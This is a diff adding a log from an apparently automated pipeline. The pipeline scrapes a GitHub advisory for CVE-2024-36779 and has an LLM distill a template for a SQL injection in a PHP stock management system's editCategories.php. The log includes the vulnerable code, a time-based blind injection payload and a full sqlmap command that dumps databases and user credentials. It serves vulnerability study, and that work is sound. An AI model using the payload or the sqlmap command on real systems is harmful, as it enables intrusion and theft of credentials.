@@ -1,0 +1,70 @@
+2026-08-09 19:38:31,841 - INFO     - Detected GitHub Security Advisory URL: https://github.com/advisories/GHSA-crg8-w24w-qvmq
+2026-08-09 19:38:31,841 - INFO     - Advisory ID: GHSA-crg8-w24w-qvmq
+2026-08-09 19:38:31,842 - INFO     - Fetching via web scraping...
+2026-08-09 19:38:32,911 - INFO     - Found CVE ID(s): CVE-2024-36779
+2026-08-09 19:38:32,913 - INFO     - Successfully extracted content from GitHub Security Advisory via web scraping
+2026-08-09 19:38:33,733 - INFO     - Detected GitHub Issue URL: https://github.com/CveSecLook/cve/issues/42
+2026-08-09 19:38:33,733 - INFO     - Repository: CveSecLook/cve, Issue: #42
+2026-08-09 19:38:49,205 - INFO     -   Found 6 image(s) in issue
+2026-08-09 19:38:49,208 - INFO     -   Processing image 1/6 with Gemini Vision: 1
+2026-08-09 19:38:51,426 - INFO     -     ✓ Gemini Vision extracted 749 chars
+2026-08-09 19:38:51,427 - INFO     -   Processing image 2/6 with Gemini Vision: 2
+2026-08-09 19:38:53,419 - INFO     -     ✓ Gemini Vision extracted 379 chars
+2026-08-09 19:38:53,420 - INFO     -   Processing image 3/6 with Gemini Vision: 3
+2026-08-09 19:38:55,413 - INFO     -     ✓ Gemini Vision extracted 1006 chars
+2026-08-09 19:38:55,414 - INFO     -   Processing image 4/6 with Gemini Vision: 4
+2026-08-09 19:39:00,359 - INFO     -     ✓ Gemini Vision extracted 3637 chars
+2026-08-09 19:39:00,359 - INFO     -   Processing image 5/6 with Gemini Vision: 5
+2026-08-09 19:39:02,746 - INFO     -     ✓ Gemini Vision extracted 1266 chars
+2026-08-09 19:39:02,747 - INFO     -   Processing image 6/6 with Gemini Vision: 6
+2026-08-09 19:39:04,407 - INFO     -     ✓ Gemini Vision extracted 475 chars
+2026-08-09 19:39:04,407 - INFO     - Successfully extracted content from GitHub Issue
+2026-08-09 19:39:05,720 - INFO     - Requesting LLM to distill thought-template...
+2026-08-09 19:39:09,144 - INFO     - Distilled thought-template:
+### Vulnerability Class: SQL Injection in Stock Management System in PHP 1.0 editCategories.php (CWE-89)
+
+**Core Principle / Root Cause**: The fundamental weakness lies in the direct, unsanitized embedding of user-supplied HTTP POST parameters (`$_POST['editCategoriesName']`) directly into a dynamic SQL query string. This trusts user input implicitly and allows attackers to manipulate the structure of the SQL command executed against the database.
+
+**Attack Pattern / Methodology**:
+- **HTTP Endpoint**: The vulnerable functionality is handled by the `editCategories.php` script, which processes HTTP POST requests containing category parameters without prior authorization checks.
+- **Vulnerable Parameter**: The `editCategoriesName` parameter is vulnerable to SQL injection because its input value is concatenated directly into the `UPDATE` SQL statement's string representation.
+- **Payload Structure**: Attackers leverage blind SQL injection techniques (such as boolean-based or time-based blind payloads utilizing conditional evaluation and `SLEEP()` functions) to infer database contents or extract information iteratively.
+
+**Detection / Verification Strategy**:
+1. Identify POST endpoints that handle database modification or retrieval operations (e.g., `editCategories.php`).
+2. Supply a malicious payload within string-based parameters like `editCategoriesName` that attempts to alter the logical flow (e.g., appending conditional statements or time delays).
+3. Observe differences in application responses or response delays (such as a 5-second delay introduced via `SLEEP(5)`) to confirm that SQL commands are being evaluated and executed by the backend database.
+4. Alternatively, use automated assessment tools like `sqlmap` to systematically test injection parameters and dump underlying database structures.
+
+**Concrete Example Analysis**:
+The vulnerability is instantiated in `editCategories.php` where variables are directly retrieved from the `$_POST` superglobal and concatenated into an SQL query:
+
+```php
+	$brandName = $_POST['editCategoriesName'];
+  $brandStatus = $_POST['editCategoriesStatus']; 
+  $categoriesId = $_POST['editCategoriesId'];
+
+	$sql = "UPDATE categories SET categories_name = '$brandName', categories_active = '$brandStatus' WHERE categories_id = '$categoriesId'";
+
+	if($connect->query($sql) === TRUE) {
+	 	$valid['success'] = true;
+		$valid['messages'] = "Successfully Updated";	
+	}
+```
+
+Because `$brandName` is enclosed in single quotes without prior escaping or parameterization, an attacker can supply payloads containing single quotes and SQL operators. For example, using time-based injection:
+
+```text
+editCategoriesName=1' AND (SELECT 9162 FROM (SELECT(SLEEP(5)))eYsz)-- sSlF&editCategoriesStatus=1&editCategoriesId=7
+```
+
+This transforms the executed query into:
+```sql
+UPDATE categories SET categories_name = '1' AND (SELECT 9162 FROM (SELECT(SLEEP(5)))eYsz)-- ', categories_active = '1' WHERE categories_id = '7'
+```
+
+**Exploitation Outcome**: Automated execution using `sqlmap` with the command:
+```bash
+python sqlmap.py -u "http://localhost/stock/php_action/editCategories.php" --data="editCategoriesName=1&editCategoriesStatus=1&editCategoriesId=7" --method=POST --dbms=mysql --level=5 --risk=3 --batch --dbs --dump
+```
+Confirmed both boolean-based and time-based blind injection vectors. The tool successfully enumerated available databases (identifying 23 databases including `stock`), and subsequently dumped sensitive schema contents including internal tables like `brands`, `product`, `order_item`, and user credentials from the `users` table.
